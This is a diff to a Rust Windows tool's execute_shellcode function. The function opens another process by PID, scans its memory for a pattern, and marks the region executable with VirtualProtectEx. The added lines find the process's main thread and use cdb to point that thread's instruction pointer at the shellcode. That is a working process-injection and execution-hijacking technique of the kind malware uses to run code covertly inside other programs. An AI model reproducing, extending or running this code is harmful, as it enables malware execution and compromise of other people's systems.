@@ -1,6 +1,6 @@
 use std::ffi::c_void;
 use std::mem;
-use std::path::PathBuf;
+use widestring::U16CString;
 use windows::Win32::Foundation::{CloseHandle, GetLastError, HANDLE};
 use windows::Win32::System::Diagnostics::Debug::ReadProcessMemory;
 use windows::Win32::System::Memory::{
@@ -12,10 +12,12 @@ use windows::Win32::System::SystemInformation::{GetNativeSystemInfo, SYSTEM_INFO
 use windows::Win32::System::Threading::{
     OpenProcess, PROCESS_QUERY_INFORMATION, PROCESS_VM_OPERATION, PROCESS_VM_READ, Sleep,
 };
+use crate::cdb::change_thread_rip;
+use crate::thread_enum::get_main_thread_id;
 
 const CHUNK_SIZE: usize = 1024 * 1024;
-// Add cdb_path: U16CString
-pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: PathBuf) -> bool {
+
+pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16CString) -> bool {
     let process_handle = unsafe {
         match OpenProcess(
             PROCESS_VM_OPERATION | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION,
@@ -81,7 +83,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: Pat
 
     let mut old_protection = PAGE_PROTECTION_FLAGS(0);
 
-    println!("Changing Protection....");
+    println!(" \\___Changing Protection....");
     unsafe { Sleep(1000) }
 
     if unsafe {
@@ -106,6 +108,17 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: Pat
         "[+] VirtualProtectEx OK: 0x{:x} size={}  old=0x{:x} new=0x{:x}\n",
         result, shellcode_size, old_protection.0, PAGE_EXECUTE_READ.0
     );
+
+    let Some(main_thread) = get_main_thread_id(process_id) else {
+        eprintln!("[-] Could not find main thread for PID {process_id}");
+        return false;
+    };
+    println!("[+] Found main thread ID {main_thread}");
+
+    if !change_thread_rip(cdb_path, process_id, main_thread, address as usize, 30000) {
+        println!("[-] Could not change thread rip via cdb");
+        return false;
+    }
 
     true
 }
@@ -140,8 +153,8 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
             let mut region_base = mem_info.BaseAddress as usize;
             let mut region_end = region_base + mem_info.RegionSize;
 
-            let is_private = (mem_info.Type == MEM_PRIVATE);
-            let is_committed = (mem_info.State == MEM_COMMIT);
+            let is_private = mem_info.Type == MEM_PRIVATE;
+            let is_committed = mem_info.State == MEM_COMMIT;
             let is_readable = (mem_info.Protect
                 & (PAGE_READONLY
                     | PAGE_READWRITE
